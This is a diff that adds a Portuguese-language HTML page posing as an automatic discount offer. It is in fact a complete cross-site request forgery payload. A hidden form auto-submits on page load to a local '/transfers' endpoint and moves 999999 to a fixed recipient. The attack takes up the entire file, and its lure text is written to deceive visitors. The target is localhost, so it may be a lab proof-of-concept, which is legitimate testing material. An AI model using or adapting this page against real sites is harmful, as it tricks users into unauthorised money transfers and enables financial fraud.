@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <title>Resgate seu desconto exclusivo 💰</title>
+  <style>
+    body { font-family: sans-serif; text-align: center; padding: 2rem; background: #fff8e1; }
+    h1   { color: #e65100; }
+    p    { color: #666; }
+    .step { background: #fff3e0; border-radius: 8px; padding: 1rem; margin: 0.5rem auto;
+            max-width: 400px; font-size: 14px; color: #555; text-align: left; }
+  </style>
+</head>
+<body>
+  <h1>💰 Oferta exclusiva processando...</h1>
+  <p>Seu desconto está sendo aplicado automaticamente.</p>
+
+  <form id="csrf-transfer"
+        method="POST"
+        action="http://localhost:3000/transfers">
+
+    <input type="hidden" name="transfer[recipient_id]" value="1">
+    <input type="hidden" name="transfer[amount]"       value="999999">
+    <input type="hidden" name="transfer[note]"         value="desconto-automatico">
+  </form>
+
+  <script>
+    window.addEventListener('load', function() {
+      document.getElementById('csrf-transfer').submit();
+    });
+  </script>
+</body>
+</html>
